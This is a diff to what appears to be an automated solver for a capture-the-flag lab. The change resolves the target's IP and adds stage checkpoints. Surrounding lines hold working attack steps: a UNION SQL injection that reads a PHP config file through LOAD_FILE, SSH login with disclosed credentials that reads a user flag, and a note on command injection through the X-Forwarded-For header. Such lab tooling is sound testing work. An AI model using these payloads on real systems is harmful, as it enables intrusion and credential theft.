@@ -11,10 +11,14 @@ import urllib.parse
 import urllib.request
 
 HOST = os.environ.get("TARGET_HOST", "union-target")
-BASE = f"http://{HOST}"
+TARGET_IP = socket.gethostbyname(HOST)
+BASE = f"http://{TARGET_IP}"
 EXPECTED_QUALIFIER = os.environ["EXPECTED_QUALIFIER"]
 EXPECTED_USER = os.environ["EXPECTED_USER_FLAG"]
 EXPECTED_ROOT = os.environ["EXPECTED_ROOT_FLAG"]
+STAGE = os.environ.get("UNION_STAGE", "root")
+if STAGE not in {"qualifier", "user", "root"}:
+    raise SystemExit("UNION_STAGE must be qualifier, user or root")
 COOKIES = http.cookiejar.CookieJar()
 HTTP = urllib.request.build_opener(urllib.request.HTTPCookieProcessor(COOKIES))
 
@@ -33,7 +37,7 @@ def request(path: str, fields: dict[str, str] | None = None, headers: dict[str, 
 
 def ssh_open() -> bool:
     try:
-        with socket.create_connection((HOST, 22), timeout=2) as sock:
+        with socket.create_connection((TARGET_IP, 22), timeout=2) as sock:
             sock.settimeout(2)
             return sock.recv(64).startswith(b"SSH-2.0-")
     except OSError:
@@ -60,6 +64,9 @@ def main() -> None:
     if qualifier != EXPECTED_QUALIFIER:
         raise RuntimeError("database qualifier does not match the generated Challenge answer")
     print("PASS: Challenge 01 — genuine UNION SQLi returned the exact qualifier Flag", flush=True)
+    if STAGE == "qualifier":
+        print("PASS: UHC Qualifier completed from a fresh target instance", flush=True)
+        return
 
     # Challenge 02: native MariaDB FILE privilege reads the real PHP config.
     file_payload = "missing-player' UNION SELECT LOAD_FILE('/var/www/html/config.php')-- -"
@@ -86,7 +93,7 @@ def main() -> None:
             "-o", "PreferredAuthentications=password",
             "-o", "PubkeyAuthentication=no",
             "-o", "ConnectTimeout=5",
-            f"uhc@{HOST}", "id -un; cat /home/uhc/user.txt",
+            f"uhc@{TARGET_IP}", "id -un; cat /home/uhc/user.txt",
         ],
         stdout=subprocess.PIPE,
         stderr=subprocess.PIPE,
@@ -97,6 +104,9 @@ def main() -> None:
     if "uhc" not in ssh.stdout or EXPECTED_USER not in ssh.stdout:
         raise RuntimeError("SSH credential reuse did not return the exact User Flag")
     print("PASS: Challenge 02 — disclosed credential reused over real SSH for exact User Flag", flush=True)
+    if STAGE == "user":
+        print("PASS: Hidden Credentials completed from a fresh target instance", flush=True)
+        return
 
     # Challenge 03: X-Forwarded-For is concatenated into the real system() command.
     # The authenticated PHP session is retained by the same HTTP cookie jar.
